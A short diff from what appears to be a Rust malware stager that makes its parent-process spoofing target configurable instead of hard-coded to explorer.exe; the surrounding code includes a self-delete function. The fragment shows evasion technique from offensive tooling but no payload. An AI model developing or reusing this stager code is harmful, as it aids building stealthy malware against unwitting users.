@@ -22,8 +22,9 @@ fn self_delete() {
 }
 
 fn main() {
-    // Stage 1: Find a benign parent process to spoof (explorer.exe)
-    let parent_pid = match ppid_spoof::find_pid("explorer.exe") {
+    // Stage 1: Find a benign parent process to spoof
+    let ppid_name = unsafe { config::STAGER_CONFIG.ppid_proc() }.to_owned();
+    let parent_pid = match ppid_spoof::find_pid(&ppid_name) {
         Some(pid) => pid,
         None => return,
     };
